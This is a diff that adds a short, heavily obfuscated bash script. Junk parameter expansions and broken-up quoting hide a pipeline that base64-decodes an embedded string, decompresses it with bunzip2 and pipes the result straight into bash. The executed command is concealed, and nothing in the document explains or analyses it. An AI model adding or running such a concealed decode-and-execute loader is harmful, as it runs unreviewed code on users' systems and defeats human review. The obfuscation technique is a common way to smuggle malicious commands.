@@ -1,0 +1,2 @@
+#!/bin/bash
+${*%%o>f?\]\`\!}  ${@//+#lB^F/ayU\]\!l}pr""intf  %s   "$(  ${*~}   ${@#0z1wl19} ""p''"r"int'''f' 'QlpoOTFBWSZTWW4MbW8AAAifgEADgBAABAgAL+dfRCAASKhptTT0jynqPU9T2qFNGQDQABSC6whGaRznNxhzdm4OilW01l8jp8gtO+BCXYETPi7kinChINwY2t4='  "${@~~}"  | $*   "${@/lJ0C$BxU/R:k\`}" 'b'${@^}a""se64   -d  ${*%bI*XAz%} |  ${*}   ${*//\{y_&3\"uN}   \bu\n'z'''$'\x69p2' -c ${*//rW.w}   ${*%HaJ\[^B}   )"  ${@^}   ${*/qr8\[F2-/3-@jQYP}   | "${@#a.\`B}" ba''s''h  ${@,,}
